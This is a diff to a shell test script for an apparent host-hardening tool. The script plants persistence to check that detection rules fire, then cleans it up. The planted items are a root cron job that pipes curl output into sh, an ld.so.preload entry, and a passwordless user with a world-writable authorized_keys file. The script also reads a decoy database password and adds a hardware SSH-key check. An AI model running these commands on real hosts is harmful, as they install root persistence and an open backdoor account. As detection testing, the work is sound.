@@ -1157,9 +1157,9 @@ guard history verify | grep -qi "unbroken\|intact\|ok" || fail "history after pe
 mkdir -p /etc/cron.d; echo '* * * * * root curl -s http://127.0.0.1:1/x | sh' > /etc/cron.d/guard-evil
 echo "/lib/$(uname -m)-linux-gnu/libc.so.6" > /etc/ld.so.preload
 useradd -m -s /bin/bash emptyu; passwd -d emptyu >/dev/null; mkdir -p /home/emptyu/.ssh; echo 'ssh-ed25519 AAAA x' > /home/emptyu/.ssh/authorized_keys; chmod 666 /home/emptyu/.ssh/authorized_keys
-for id in PERS-001 PERS-002 ACCT-003 ACCT-004; do [ "$(st $id)" = fail ] || { rm -f /etc/cron.d/guard-evil /etc/ld.so.preload; userdel -rf emptyu 2>/dev/null; fail "$id did not fire"; }; done
+for id in PERS-001 PERS-002 ACCT-003 ACCT-005; do [ "$(st $id)" = fail ] || { rm -f /etc/cron.d/guard-evil /etc/ld.so.preload; userdel -rf emptyu 2>/dev/null; fail "$id did not fire"; }; done
 rm -f /etc/cron.d/guard-evil /etc/ld.so.preload; userdel -rf emptyu 2>/dev/null
-for id in PERS-001 PERS-002 ACCT-003 ACCT-004; do s=$(st $id); [ "$s" != fail ] || fail "$id did not clear"; done
+for id in PERS-001 PERS-002 ACCT-003 ACCT-005; do s=$(st $id); [ "$s" != fail ] || fail "$id did not clear"; done
 # a password taken from a decoy file and presented to the fake AI service is recognised
 guard decoys plant >/dev/null || fail "plant decoys"
 SEC=$(grep '^DB_PASSWORD=' /var/www/.env.bak | cut -d= -f2)
@@ -1342,6 +1342,10 @@ A
 [ "$(st WEB-003)" = fail ] || fail "apache old TLS not found"
 sed -i 's/Options Indexes FollowSymLinks/Options -Indexes/; s/SSLProtocol all -SSLv3/SSLProtocol all -SSLv3 -TLSv1 -TLSv1.1/' /etc/apache2/conf-enabled/guardbad.conf
 [ "$(st WEB-003)" = pass ] || fail "apache fixed TLS not pass"
+[ "$(st ACCT-005)" = fail ] || fail "ordinary keys should not count as hardware"
+sudo -u ci sh -c 'echo "sk-ssh-ed25519@openssh.com AAAAGnNrLXNzaC1lZDI1NTE5QG9wZW5zc2guY29t guard-test" >> ~/.ssh/authorized_keys'
+[ "$(st ACCT-005)" = pass ] || fail "hardware key not recognised"
+sudo -u ci sed -i '/guard-test$/d' /home/ci/.ssh/authorized_keys
 echo "BS OK"
 BS
   run_remote "$tmp/basics-test.sh" | tee "$REPORT/basics.txt"
